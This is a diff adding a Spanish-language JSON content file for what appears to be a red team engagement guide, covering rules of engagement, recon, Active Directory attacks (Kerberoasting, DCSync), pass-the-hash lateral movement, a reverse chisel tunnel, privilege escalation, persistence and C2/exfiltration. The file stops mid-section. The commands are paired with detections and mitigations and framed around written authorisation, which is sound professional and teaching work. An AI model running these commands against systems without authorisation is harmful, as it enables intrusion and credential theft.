@@ -1,0 +1,1328 @@
+{
+ "sections": [
+  {
+   "id": "rules",
+   "icon": "📜",
+   "title": "Reglas de Compromiso (RoE)",
+   "badge": "Autorización y alcance",
+   "desc": "Ningún engagement arranca sin autorización escrita. Esto no es un formalismo: es lo que separa un pentest de un delito.",
+   "content": [
+    {
+     "type": "callout",
+     "s": "d",
+     "title": "⚠️ Regla cero",
+     "body": "Sin una carta de autorización (Rules of Engagement / Statement of Work) firmada por alguien con autoridad real sobre el activo, no hay testing. Verificá que el firmante sea dueño del activo, no un tercero (ej: no aceptes autorización de un cliente para atacar infraestructura de un proveedor cloud sin el OK del proveedor)."
+    },
+    {
+     "type": "sub",
+     "title": "Qué tiene que definir el RoE"
+    },
+    {
+     "type": "table",
+     "h": [
+      "Campo",
+      "Por qué importa"
+     ],
+     "r": [
+      [
+       "Alcance (IPs, dominios, rangos CIDR, apps)",
+       "Lo que no está listado, no se toca. Ante la duda, se pregunta antes, no después"
+      ],
+      [
+       "Exclusiones",
+       "Sistemas críticos de producción, terceros, integraciones SaaS que no son del cliente"
+      ],
+      [
+       "Ventana horaria",
+       "Fuera de horario laboral para minimizar impacto, o 24/7 si el cliente lo pide explícitamente"
+      ],
+      [
+       "Técnicas permitidas/prohibidas",
+       "¿DoS está permitido? ¿Ingeniería social a empleados? ¿Ataques físicos?"
+      ],
+      [
+       "Contacto de emergencia",
+       "Teléfono de guardia por si algo sale mal (servicio caído, alerta real disparada)"
+      ],
+      [
+       "Manejo de datos sensibles",
+       "Qué hacer si encontrás PII, credenciales reales o datos de otros clientes"
+      ],
+      [
+       "Cadena de custodia de hallazgos",
+       "Cómo se entregan evidencias (cifradas, con expiración, canal seguro)"
+      ]
+     ]
+    },
+    {
+     "type": "checklist",
+     "id": "roe-pre",
+     "title": "Checklist pre-engagement",
+     "items": [
+      {
+       "id": "auth",
+       "label": "Autorización escrita firmada por el dueño del activo (no un intermediario)"
+      },
+      {
+       "id": "scope",
+       "label": "Alcance definido por escrito: IPs/CIDR, dominios, apps, cuentas de prueba"
+      },
+      {
+       "id": "excl",
+       "label": "Exclusiones explícitas (sistemas de producción crítica, terceros)"
+      },
+      {
+       "id": "window",
+       "label": "Ventana horaria y días acordados"
+      },
+      {
+       "id": "emergency",
+       "label": "Contacto de emergencia del cliente confirmado (teléfono + email)"
+      },
+      {
+       "id": "legal",
+       "label": "Revisión legal si el alcance cruza jurisdicciones o incluye datos regulados"
+      },
+      {
+       "id": "backup",
+       "label": "Cliente confirma que tiene backups recientes de los sistemas en alcance"
+      },
+      {
+       "id": "getout",
+       "label": "Plan de \"get out of jail\": documento firmado que te cubre legalmente durante el test"
+      }
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "w",
+     "title": "🛑 Stop condition",
+     "body": "Si durante el test encontrás algo que no estaba en el plan — un sistema de un tercero accesible desde el objetivo, datos de otros clientes, o indicios de un compromiso real ya existente (otro atacante en la red) — PARÁ y notificá al contacto de emergencia antes de seguir. No es tu incidente para resolver, es tuyo para reportar."
+    }
+   ]
+  },
+  {
+   "id": "fases",
+   "icon": "🧭",
+   "title": "Metodología y Fases",
+   "badge": "PTES + MITRE ATT&CK",
+   "desc": "Un engagement de red team sigue fases reconocibles. Mapearlas a MITRE ATT&CK facilita el reporting y le da al blue team un lenguaje común.",
+   "content": [
+    {
+     "type": "grid",
+     "items": [
+      {
+       "i": "1️⃣",
+       "t": "Reconocimiento",
+       "d": "OSINT, enumeración pasiva y activa del objetivo. Sin tocar sistemas si es pasivo.",
+       "g": "TA0043 Reconnaissance"
+      },
+      {
+       "i": "2️⃣",
+       "t": "Acceso inicial",
+       "d": "Phishing, explotación de servicios expuestos, credenciales filtradas, acceso físico.",
+       "g": "TA0001 Initial Access"
+      },
+      {
+       "i": "3️⃣",
+       "t": "Ejecución",
+       "d": "Correr el primer payload o comando en el objetivo.",
+       "g": "TA0002 Execution"
+      },
+      {
+       "i": "4️⃣",
+       "t": "Persistencia",
+       "d": "Asegurar que el acceso sobreviva un reinicio o un cierre de sesión.",
+       "g": "TA0003 Persistence"
+      },
+      {
+       "i": "5️⃣",
+       "t": "Escalada de privilegios",
+       "d": "De usuario estándar a admin local, de admin local a Domain Admin.",
+       "g": "TA0004 Privilege Escalation"
+      },
+      {
+       "i": "6️⃣",
+       "t": "Movimiento lateral",
+       "d": "Saltar de un host a otro usando credenciales, tickets o relays.",
+       "g": "TA0008 Lateral Movement"
+      },
+      {
+       "i": "7️⃣",
+       "t": "Exfiltración / objetivo final",
+       "d": "Demostrar impacto real: acceso a datos sensibles, control de dominio, lo que diga el RoE.",
+       "g": "TA0010 Exfiltration"
+      },
+      {
+       "i": "8️⃣",
+       "t": "Limpieza y reporte",
+       "d": "Revertir cambios persistentes, documentar cada paso con evidencia reproducible.",
+       "g": "Cleanup"
+      }
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "i",
+     "title": "📎 Por qué mapear a ATT&CK",
+     "body": "Cada técnica usada en el engagement debería poder citarse con su ID de MITRE ATT&CK (ej: T1558.003 Kerberoasting). Esto le permite al blue team verificar directamente si sus detecciones cubrían esa técnica, y conecta el hallazgo con la matriz de detección que ya tengan construida."
+    },
+    {
+     "type": "sub",
+     "title": "Red Team vs Pentest vs Purple Team"
+    },
+    {
+     "type": "table",
+     "h": [
+      "",
+      "Objetivo",
+      "Alcance",
+      "Blue team avisado"
+     ],
+     "r": [
+      [
+       "Pentest",
+       "Encontrar la mayor cantidad de vulnerabilidades posible",
+       "Acotado (una app, una red)",
+       "Sí, generalmente"
+      ],
+      [
+       "Red Team",
+       "Simular un adversario real y medir tiempo de detección/respuesta",
+       "Amplio, objetivo-based (ej: \"llegar a Domain Admin\")",
+       "No, es parte del test"
+      ],
+      [
+       "Purple Team",
+       "Validar detecciones específicas junto al blue team en vivo",
+       "Técnica por técnica, colaborativo",
+       "Sí, están en la misma sala"
+      ]
+     ]
+    }
+   ]
+  },
+  {
+   "id": "osint",
+   "icon": "🔎",
+   "title": "OSINT y Reconocimiento",
+   "badge": "Pasivo primero",
+   "desc": "Todo lo que se puede aprender del objetivo sin tocarlo. Reduce el ruido de las fases activas y suele revelar el vector de acceso inicial más fácil.",
+   "content": [
+    {
+     "type": "table",
+     "h": [
+      "Herramienta",
+      "Para qué",
+      "Comando / uso"
+     ],
+     "r": [
+      [
+       "amass",
+       "Enumeración de subdominios (pasiva y activa)",
+       "<span class=\"fn\">amass</span> enum -passive -d {{DOMAIN}}"
+      ],
+      [
+       "subfinder",
+       "Subdominios vía fuentes OSINT, rápido",
+       "<span class=\"fn\">subfinder</span> -d {{DOMAIN}} -silent"
+      ],
+      [
+       "theHarvester",
+       "Emails, subdominios y hosts desde buscadores y fuentes públicas",
+       "<span class=\"fn\">theHarvester</span> -d {{DOMAIN}} -b all"
+      ],
+      [
+       "Shodan / Censys",
+       "Servicios e infraestructura expuesta a internet",
+       "shodan search org:\"Empresa\" | censys search 'services.service_name: RDP'"
+      ],
+      [
+       "crt.sh",
+       "Certificados TLS emitidos → revela subdominios internos",
+       "curl -s 'https://crt.sh/?q=%25.{{DOMAIN}}&output=json'"
+      ],
+      [
+       "LinkedIn / Google dorking",
+       "Estructura org, nombres para generar diccionario de usuarios y pretextos de phishing",
+       "site:linkedin.com \"{{DOMAIN}}\" · site:{{DOMAIN}} filetype:pdf"
+      ],
+      [
+       "GitHub / GitLab dorking",
+       "Secretos filtrados en repos públicos o commits viejos",
+       "trufflehog github --org={{DOMAIN}} · gitleaks detect"
+      ],
+      [
+       "Wayback Machine / gau",
+       "Endpoints y parámetros históricos que ya no se linkean",
+       "<span class=\"fn\">gau</span> {{DOMAIN}} | grep -E '\\.(php|aspx|jsp)\\?' "
+      ]
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "w",
+     "title": "⚠️ Pasivo ≠ sin riesgo legal",
+     "body": "Consultar fuentes públicas (certificados, buscadores, redes sociales) normalmente no toca el objetivo, pero igual tiene que estar dentro del alcance acordado. Escanear infraestructura de terceros que aparece en los resultados (CDNs, proveedores cloud compartidos) está prohibido salvo que esté explícitamente autorizado."
+    },
+    {
+     "type": "sub",
+     "title": "Generar diccionario de usuarios"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "lines": [
+      "# Convención típica: nombre.apellido, inicial+apellido, etc.",
+      "# Con nombres recolectados de LinkedIn/theHarvester, generar formatos comunes:",
+      "cat nombres.txt | while read nombre apellido; do",
+      "  echo \"${nombre}.${apellido}@{{DOMAIN}}\"",
+      "  echo \"${nombre:0:1}${apellido}@{{DOMAIN}}\"",
+      "  echo \"${nombre}@{{DOMAIN}}\"",
+      "done > usuarios_candidatos.txt"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "scanning",
+   "icon": "📡",
+   "title": "Escaneo y Descubrimiento",
+   "badge": "Recon activo",
+   "desc": "Primer contacto con la infraestructura del objetivo. Acá el ruido ya es inevitable: hacelo dentro de la ventana horaria acordada.",
+   "content": [
+    {
+     "type": "sub",
+     "title": "Descubrimiento de hosts y puertos"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "lines": [
+      "# Descubrimiento rápido de hosts vivos",
+      "nmap -sn {{TARGET}}/24 -oA descubrimiento",
+      "",
+      "# Escaneo de puertos completo, rápido (todos los puertos TCP)",
+      "masscan -p1-65535 {{TARGET}} --rate 1000 -oG masscan.out",
+      "",
+      "# Escaneo de servicios y versiones sobre los puertos encontrados",
+      "nmap -sV -sC -p$(cat puertos.txt | tr '\\n' ',') {{TARGET}} -oA servicios",
+      "",
+      "# UDP (más lento, priorizar puertos conocidos)",
+      "nmap -sU --top-ports 50 {{TARGET}}"
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "Enumeración de servicios comunes"
+    },
+    {
+     "type": "table",
+     "h": [
+      "Puerto/Servicio",
+      "Qué buscar",
+      "Herramienta"
+     ],
+     "r": [
+      [
+       "445 SMB",
+       "Null sessions, shares abiertos, versión vulnerable a EternalBlue",
+       "<span class=\"fn\">netexec</span> smb {{TARGET}} -u '' -p '' --shares"
+      ],
+      [
+       "389/636 LDAP",
+       "Bind anónimo, estructura del directorio",
+       "ldapsearch -x -H ldap://{{DC}} -s base"
+      ],
+      [
+       "3389 RDP",
+       "NLA habilitado/deshabilitado, versión",
+       "nmap --script rdp-enum-encryption -p3389 {{TARGET}}"
+      ],
+      [
+       "5985/5986 WinRM",
+       "Acceso remoto de PowerShell disponible",
+       "<span class=\"fn\">netexec</span> winrm {{TARGET}} -u {{USER}} -p '{{PASS}}'"
+      ],
+      [
+       "80/443 HTTP(S)",
+       "Tecnologías, paneles de admin, versiones con CVEs conocidos",
+       "whatweb {{TARGET}} · nuclei -u https://{{TARGET}}"
+      ],
+      [
+       "25/465/587 SMTP",
+       "Relay abierto, verificación de usuarios (VRFY)",
+       "smtp-user-enum -M VRFY -U usuarios.txt -t {{TARGET}}"
+      ]
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "i",
+     "title": "📎 Ruido vs sigilo",
+     "body": "En un red team (a diferencia de un pentest clásico) el objetivo suele incluir medir detección. Escaneos agresivos (-T4/-T5, todos los puertos) disparan alertas fácil. Si el objetivo es sigilo, usar -T2, fragmentar (-f), y escanear de a rangos chicos espaciados en el tiempo."
+    }
+   ]
+  },
+  {
+   "id": "initial-access",
+   "icon": "🪝",
+   "title": "Acceso Inicial",
+   "badge": "El primer pie adentro",
+   "desc": "Las técnicas más comunes para obtener el primer punto de apoyo, dentro de lo autorizado en el RoE.",
+   "content": [
+    {
+     "type": "table",
+     "h": [
+      "Vector",
+      "Descripción",
+      "Consideraciones"
+     ],
+     "r": [
+      [
+       "Phishing con pretexto",
+       "Email dirigido simulando una comunicación legítima (IT, RRHH, proveedor) que lleva a credential harvesting o a abrir un documento",
+       "Requiere autorización explícita para ingeniería social en el RoE. Documentar el pretexto usado y a quién se envió, para el reporte"
+      ],
+      [
+       "Servicios externos vulnerables",
+       "Explotación de un CVE conocido en un servicio expuesto a internet (VPN, webmail, aplicación desactualizada)",
+       "Verificar que el CVE a explotar esté dentro del alcance y que no genere denegación de servicio no autorizada"
+      ],
+      [
+       "Credenciales filtradas / password spraying",
+       "Usar credenciales de breaches públicos o probar contraseñas comunes contra cuentas válidas",
+       "Respetar el umbral de intentos para no bloquear cuentas (lockout policy) a menos que se busque medir eso"
+      ],
+      [
+       "Acceso físico",
+       "Tailgating, dejar un dispositivo (USB drop) en el sitio del cliente",
+       "Solo si está explícitamente autorizado; llevar la carta de autorización encima durante la actividad física"
+      ]
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "Password spraying (respetando lockout)"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "lines": [
+      "# Confirmar política de bloqueo ANTES de spraying (ej: con netexec --policy)",
+      "netexec smb {{DC}} -u usuarios.txt -p '' --shares 2>/dev/null",
+      "",
+      "# Spray espaciado: una contraseña contra todos los usuarios, con pausa entre rondas",
+      "# para no superar el umbral de intentos fallidos de la política de dominio",
+      "netexec smb {{DC}} -u usuarios.txt -p 'Primavera2026!' --continue-on-success"
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "w",
+     "title": "⚠️ Riesgo de lockout",
+     "body": "Password spraying mal calculado puede bloquear cuentas de usuarios reales en producción — un incidente que el cliente va a notar de inmediato. Siempre confirmá la política de bloqueo de cuentas del dominio antes de lanzar cualquier spray, y calculá el intervalo entre intentos con margen."
+    }
+   ]
+  },
+  {
+   "id": "ad-enum",
+   "icon": "🗂️",
+   "title": "Enumeración de Active Directory",
+   "badge": "BloodHound + netexec",
+   "desc": "Una vez con credenciales de dominio (aunque sean de un usuario estándar), mapear el AD es el paso que más información da por minuto invertido.",
+   "content": [
+    {
+     "type": "sub",
+     "title": "BloodHound / SharpHound"
+    },
+    {
+     "type": "code",
+     "lang": "powershell",
+     "lines": [
+      "# Recolectar datos del dominio (desde un host unido al dominio, con credenciales válidas)",
+      ".\\SharpHound.exe -c All -d {{DOMAIN}} --zipfilename collection.zip",
+      "",
+      "# Alternativa sin tocar disco, vía Python, desde Linux",
+      "bloodhound-python -u {{USER}} -p '{{PASS}}' -d {{DOMAIN}} -dc {{DC}} -c All"
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "i",
+     "title": "🎯 Qué buscar en BloodHound",
+     "body": "Caminos marcados en rojo hacia \"Domain Admins\": sesiones de admins en hosts comprometibles, permisos de GenericAll/WriteDacl sobre objetos privilegiados, delegación Kerberos sin restricción, y grupos con nesting anidado que terminan dando privilegios no obvios a un usuario estándar."
+    },
+    {
+     "type": "sub",
+     "title": "Enumeración rápida con netexec"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "lines": [
+      "# Usuarios, grupos y política de contraseñas del dominio",
+      "netexec ldap {{DC}} -u {{USER}} -p '{{PASS}}' --users",
+      "netexec ldap {{DC}} -u {{USER}} -p '{{PASS}}' --groups",
+      "netexec smb {{DC}} -u {{USER}} -p '{{PASS}}' --pass-pol",
+      "",
+      "# Shares accesibles en todo el dominio",
+      "netexec smb {{TARGET}}/24 -u {{USER}} -p '{{PASS}}' --shares"
+     ]
+    },
+    {
+     "type": "table",
+     "h": [
+      "Dato a recolectar",
+      "Por qué"
+     ],
+     "r": [
+      [
+       "Trust relationships entre dominios/bosques",
+       "Un dominio con trust mal configurado puede ser el camino más corto a otro dominio \"seguro\""
+      ],
+      [
+       "Cuentas de servicio (SPNs)",
+       "Candidatas a Kerberoasting; suelen tener contraseñas viejas y sin rotar"
+      ],
+      [
+       "GPOs aplicadas",
+       "Pueden contener contraseñas (cPassword en Group Policy Preferences, históricamente) o rutas de persistencia"
+      ],
+      [
+       "Admins locales por host (vía BloodHound)",
+       "Revela qué host comprometer para pivotar hacia una sesión de Domain Admin"
+      ]
+     ]
+    }
+   ]
+  },
+  {
+   "id": "ad-attacks-rt",
+   "icon": "🏛️",
+   "title": "Ataques a Active Directory",
+   "badge": "Kerberoasting, DCSync y más",
+   "desc": "Las técnicas de abuso de AD más efectivas, con su detección asociada — para que el hallazgo venga con mitigación, no solo con el \"funcionó\".",
+   "content": [
+    {
+     "type": "sub",
+     "title": "Kerberoasting (T1558.003)"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "lines": [
+      "# Pedir tickets TGS de cuentas con SPN y volcarlos para crackear offline",
+      "netexec ldap {{DC}} -u {{USER}} -p '{{PASS}}' --kerberoasting kerberoast.txt",
+      "# o con Impacket",
+      "GetUserSPNs.py {{DOMAIN}}/{{USER}}:'{{PASS}}' -dc-ip {{DC}} -request",
+      "",
+      "# Crackeo offline (no toca la red del cliente)",
+      "hashcat -m 13100 kerberoast.txt rockyou.txt"
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "AS-REP Roasting (T1558.004)"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "lines": [
+      "# Contra cuentas con \"no requiere preautenticación Kerberos\" habilitado",
+      "GetNPUsers.py {{DOMAIN}}/ -usersfile usuarios.txt -dc-ip {{DC}} -no-pass -format hashcat",
+      "hashcat -m 18200 asrep.txt rockyou.txt"
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "DCSync (T1003.006)"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "lines": [
+      "# Requiere privilegios de replicación (Replicating Directory Changes) sobre el dominio",
+      "secretsdump.py {{DOMAIN}}/{{USER}}:'{{PASS}}'@{{DC}} -just-dc-ntlm"
+     ]
+    },
+    {
+     "type": "table",
+     "h": [
+      "Técnica",
+      "Requiere",
+      "Detección principal"
+     ],
+     "r": [
+      [
+       "Kerberoasting",
+       "Cualquier cuenta de dominio válida",
+       "Event 4769 con tipo de cifrado RC4 (0x17) para cuentas con SPN"
+      ],
+      [
+       "AS-REP Roasting",
+       "Cuenta con \"Do not require Kerberos preauth\" habilitado",
+       "Event 4768 sin preautenticación previa, en volumen anómalo"
+      ],
+      [
+       "DCSync",
+       "Permisos de replicación (Domain Admins, o ACL mal delegada)",
+       "Event 4662 con GUID de \"Replicating Directory Changes\" desde un host que no es un DC"
+      ],
+      [
+       "Golden Ticket",
+       "Hash NTLM o Kerberos de la cuenta krbtgt",
+       "TGT con tiempo de vida anómalo, o emitido para un usuario que no existe en el dominio"
+      ]
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "d",
+     "title": "🛡️ Mitigación que vale la pena reportar",
+     "body": "Rotar la contraseña de cuentas de servicio con SPN periódicamente, usar Managed Service Accounts (gMSA) donde sea posible, deshabilitar RC4 en favor de AES para Kerberos, y auditar membresía de grupos con permisos de replicación. Esto suele importar más en el reporte final que la técnica de explotación en sí."
+    }
+   ]
+  },
+  {
+   "id": "lateral",
+   "icon": "➡️",
+   "title": "Movimiento Lateral",
+   "badge": "Pass-the-Hash / Pass-the-Ticket",
+   "desc": "Usar credenciales o tickets obtenidos en un host para saltar a otro, sin necesitar la contraseña en texto plano.",
+   "content": [
+    {
+     "type": "table",
+     "h": [
+      "Técnica",
+      "Qué usa",
+      "Comando"
+     ],
+     "r": [
+      [
+       "Pass-the-Hash",
+       "Hash NTLM, sin necesitar la contraseña en claro",
+       "netexec smb {{TARGET}} -u {{USER}} -H {{HASH}}"
+      ],
+      [
+       "Pass-the-Ticket",
+       "Ticket Kerberos (TGT/TGS) robado o forjado",
+       "export KRB5CCNAME=ticket.ccache; psexec.py -k -no-pass {{DOMAIN}}/{{USER}}@{{TARGET}}"
+      ],
+      [
+       "OverPass-the-Hash",
+       "Hash NTLM → pedir un TGT Kerberos válido",
+       "getTGT.py {{DOMAIN}}/{{USER}} -hashes :{{HASH}}"
+      ],
+      [
+       "WMI / wmiexec",
+       "Ejecución remota vía WMI, sin dejar binario en disco",
+       "wmiexec.py {{DOMAIN}}/{{USER}}:'{{PASS}}'@{{TARGET}}"
+      ],
+      [
+       "SMB / psexec, smbexec",
+       "Ejecución remota vía servicio SMB (similar a PsExec de Sysinternals)",
+       "psexec.py {{DOMAIN}}/{{USER}}:'{{PASS}}'@{{TARGET}}"
+      ],
+      [
+       "WinRM / evil-winrm",
+       "Shell remota de PowerShell sobre WinRM",
+       "evil-winrm -i {{TARGET}} -u {{USER}} -p '{{PASS}}'"
+      ]
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "i",
+     "title": "📎 Por qué varias herramientas hacen lo mismo",
+     "body": "wmiexec, psexec y smbexec dejan artefactos distintos (eventos de servicio, procesos WMI, archivos temporales). Probarlas todas en un mismo engagement sirve para evaluar si el blue team detecta solo una técnica de ejecución remota o todas por igual."
+    },
+    {
+     "type": "sub",
+     "title": "Pivoteo de red (cuando el objetivo no es alcanzable directo)"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "lines": [
+      "# Chisel: túnel SOCKS reverso desde un host comprometido",
+      "# En el host comprometido (cliente):",
+      "chisel client {{TARGET}}:8080 R:socks",
+      "# En tu máquina (servidor), antes:",
+      "chisel server -p 8080 --reverse",
+      "# Configurar proxychains para rutear por el túnel y llegar a redes internas no expuestas"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "privesc",
+   "icon": "⬆️",
+   "title": "Escalada de Privilegios",
+   "badge": "Windows + Linux",
+   "desc": "De usuario estándar a administrador local, el paso previo casi siempre necesario antes de movimiento lateral serio.",
+   "content": [
+    {
+     "type": "sub",
+     "title": "Windows"
+    },
+    {
+     "type": "table",
+     "h": [
+      "Vector",
+      "Herramienta de enumeración",
+      "Nota"
+     ],
+     "r": [
+      [
+       "Servicios mal configurados (permisos de escritura sobre el binario/carpeta)",
+       "winPEAS, PowerUp.ps1 (Invoke-AllChecks)",
+       "Clásico desde hace años, pero sigue apareciendo en entornos sin hardening"
+      ],
+      [
+       "Tokens de privilegio habilitados (SeImpersonate, SeDebug)",
+       "whoami /priv",
+       "Explotable con herramientas tipo PrintSpoofer/GodPotato cuando corre un servicio con esos privilegios"
+      ],
+      [
+       "UAC bypass",
+       "UACME (catálogo de técnicas documentadas)",
+       "Sirve para elevar sin prompt, no para cruzar un límite de seguridad real (UAC no es un límite de seguridad según Microsoft)"
+      ],
+      [
+       "Credenciales en archivos de config / scripts",
+       "winPEAS, findstr /si password *.xml *.ini *.config",
+       "Buscar en carpetas de instalación de software, scripts de IT, Group Policy Preferences"
+      ]
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "Linux"
+    },
+    {
+     "type": "table",
+     "h": [
+      "Vector",
+      "Herramienta",
+      "Nota"
+     ],
+     "r": [
+      [
+       "Binarios SUID explotables",
+       "GTFOBins + linPEAS",
+       "Revisar cada SUID encontrado contra el catálogo de GTFOBins antes de asumir que es inofensivo"
+      ],
+      [
+       "sudo mal configurado (NOPASSWD, wildcards)",
+       "sudo -l, linPEAS",
+       "sudo -l muestra exactamente qué se puede correr como root sin contraseña"
+      ],
+      [
+       "Capabilities (cap_setuid, etc.)",
+       "getcap -r / 2>/dev/null",
+       "Equivalente moderno a SUID; a veces queda fuera del radar de auditorías viejas"
+      ],
+      [
+       "Kernel vulnerable / contenedor mal aislado",
+       "linux-exploit-suggester, chequeo de versión de kernel",
+       "En contenedores, revisar si el socket de Docker está montado (escape directo a host)"
+      ]
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "w",
+     "title": "⚠️ Exploits de kernel son de alto riesgo",
+     "body": "Un exploit de escalada por kernel puede colgar o reiniciar el sistema objetivo. En producción, documentar el hallazgo (versión vulnerable, CVE) y priorizar una prueba controlada fuera de horario pico, o directamente no ejecutarlo si el RoE no contempla riesgo de caída de servicio."
+    }
+   ]
+  },
+  {
+   "id": "persistence",
+   "icon": "🔗",
+   "title": "Persistencia",
+   "badge": "Sobrevivir un reinicio",
+   "desc": "Mecanismos para mantener el acceso. En un red team real se documentan y se revierten al cerrar el engagement; nunca se dejan \"para la próxima\".",
+   "content": [
+    {
+     "type": "table",
+     "h": [
+      "Técnica",
+      "Dónde",
+      "Detección típica"
+     ],
+     "r": [
+      [
+       "Tarea programada",
+       "schtasks /create /tn ... /sc onlogon /tr ...",
+       "Event 4698 (creación de tarea programada)"
+      ],
+      [
+       "Servicio nuevo",
+       "sc.exe create ... binPath= ...",
+       "Event 7045 (nuevo servicio instalado)"
+      ],
+      [
+       "Registry Run key",
+       "HKCU/HKLM \\...\\CurrentVersion\\Run",
+       "Monitoreo de escritura en esas claves (Sysmon Event 13)"
+      ],
+      [
+       "WMI Event Subscription",
+       "Suscripción persistente que ejecuta un comando ante un evento",
+       "Event 5861, o auditoría de __EventFilter/__EventConsumer"
+      ],
+      [
+       "Cuenta de dominio backdoor",
+       "Agregar un usuario a un grupo privilegiado, o delegación Kerberos no restringida sobre una cuenta",
+       "Cambios en membresía de grupos privilegiados (Event 4728/4732), auditoría de msDS-AllowedToDelegateTo"
+      ],
+      [
+       "Golden/Silver Ticket",
+       "Con el hash de krbtgt (golden) o de una cuenta de servicio (silver)",
+       "TGT/TGS con anomalías de tiempo de vida o cifrado inconsistente con la política del dominio"
+      ]
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "d",
+     "title": "🧹 Revertir todo al cerrar el engagement",
+     "body": "Llevar un log de cada cambio de persistencia (tarea creada, servicio instalado, cuenta agregada, clave de registro modificada) con timestamp y host. Al finalizar, revertir TODO antes de entregar el reporte. Es parte de la ética profesional, no un extra opcional."
+    }
+   ]
+  },
+  {
+   "id": "cloud-entra",
+   "icon": "☁️",
+   "title": "Cloud y Entra ID",
+   "badge": "Azure / M365",
+   "desc": "Los caminos de ataque en identidad cloud son distintos a on-prem: giran alrededor de tokens, roles y relaciones de confianza entre apps.",
+   "content": [
+    {
+     "type": "sub",
+     "title": "Enumeración"
+    },
+    {
+     "type": "table",
+     "h": [
+      "Herramienta",
+      "Para qué"
+     ],
+     "r": [
+      [
+       "ROADrecon / ROADtools",
+       "Enumeración no autenticada y autenticada de Entra ID: usuarios, apps, roles"
+      ],
+      [
+       "AzureHound",
+       "Igual que SharpHound pero para Azure/Entra ID — camino de ataques hacia roles privilegiados"
+      ],
+      [
+       "MicroBurst",
+       "Enumeración de recursos Azure mal configurados (storage accounts públicos, etc.)"
+      ],
+      [
+       "Pacu (AWS)",
+       "Framework de explotación para entornos AWS comprometidos"
+      ]
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "Caminos de ataque frecuentes"
+    },
+    {
+     "type": "grid",
+     "items": [
+      {
+       "i": "🎭",
+       "t": "Consent phishing",
+       "d": "Engañar a un usuario para que autorice una app maliciosa con permisos OAuth amplios (Mail.Read, Files.ReadWrite). No requiere contraseña ni MFA.",
+       "c": "r"
+      },
+      {
+       "i": "🔑",
+       "t": "Robo de token / refresh token",
+       "d": "Un token robado de un dispositivo comprometido puede reusarse sin volver a autenticar, a veces evadiendo MFA (si el token ya pasó ese paso).",
+       "c": "r"
+      },
+      {
+       "i": "🏢",
+       "t": "App registrations sobre-permisionadas",
+       "d": "Una app con permisos de Application (no delegados) y sin restricción de quién la puede usar es un camino directo a impersonar usuarios.",
+       "c": "y"
+      },
+      {
+       "i": "🧩",
+       "t": "Identidades administradas mal asignadas",
+       "d": "Una VM o Function App con una Managed Identity con rol de Owner sobre la suscripción es, en la práctica, un admin sin contraseña.",
+       "c": "y"
+      }
+     ]
+    },
+    {
+     "type": "callout",
+     "s": "i",
+     "title": "📎 MFA no es el final de la historia",
+     "body": "MFA bombing (spam de push notifications hasta que el usuario acepta por cansancio) y el robo de tokens de sesión post-autenticación siguen siendo vectores efectivos contra MFA tradicional. Esto justifica recomendar MFA resistente a phishing (FIDO2/passkeys) en el reporte, no solo \"activar MFA\"."
+    }
+   ]
+  },
+  {
+   "id": "exfil-c2",
+   "icon": "📤",
+   "title": "Exfiltración y C2",
+   "badge": "Canales y sigilo",
+   "desc": "Cómo se demuestra impacto real y cómo se mantiene comunicación con el implante sin ser detectado de inmediato.",
+   "content": [
+    {
+     "type": "sub",
+     "title": "Canales de Command & Control"
+    },
+    {
+     "type": "table",
+     "h": [
+      "Canal",
+      "Ventaja",
+      "Detección"
+     ],
+     "r": [
+      [
+       "HTTP/HTTPS (dominio propio o CDN)",
+       "Se mezcla con tráfico web normal",
+       "Beaconing con intervalo regular, JA3/JA3S fingerprint anómalo, dominios de corta vida"
+      ],
+      [
+       "DNS tunneling",
+       "Atraviesa firewalls que solo filtran por puerto/protocolo",
+       "Volumen anómalo de queries TXT/NULL, subdominios con entropía alta, longitud de query inusual"
+      ],
+      [
+       "Named pipes (SMB) para post-explotación interna",
+       "No sale a internet, difícil de ver desde el perímetro",
+       "Requiere monitoreo de proceso + pipe en el host (Sysmon Event 17/18)"
+      ]
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "Exfiltración de datos (demostración de impacto)"
+    },
+    {
+     "type": "callout",
+     "s": "w",
+     "title": "⚠️ Exfiltrar lo mínimo necesario",
+     "body": "El objetivo es DEMOSTRAR que el acceso a datos sensibles era posible, no copiar el dataset completo. Exfiltrar una muestra acotada (unos pocos registros, con PII enmascarada en el reporte) es suficiente evidencia y reduce el riesgo legal y operativo de manejar datos reales del cliente."
+    },
+    {
+     "type": "table",
+     "h": [
+      "Canal de exfiltración",
+      "Nota"
+     ],
+     "r": [
+      [
+       "HTTPS hacia storage propio (S3, servidor controlado)",
+       "El más común; revisar que el canal esté cifrado y sea propio del equipo de red team"
+      ],
+      [
+       "DNS (para datos muy chicos, como prueba de concepto)",
+       "Lento, pero útil para demostrar exfiltración quando HTTP está bloqueado"
+      ],
+      [
+       "Servicios cloud legítimos (Dropbox, Google Drive)",
+       "Técnica real de atacantes (\"living off trusted services\"), vale la pena simular si el blue team filtra por reputación de dominio"
+      ]
+     ]
+    }
+   ]
+  },
+  {
+   "id": "toolbox-rt",
+   "icon": "🧰",
+   "title": "Toolbox / Cheat Sheet",
+   "badge": "Comandos de referencia",
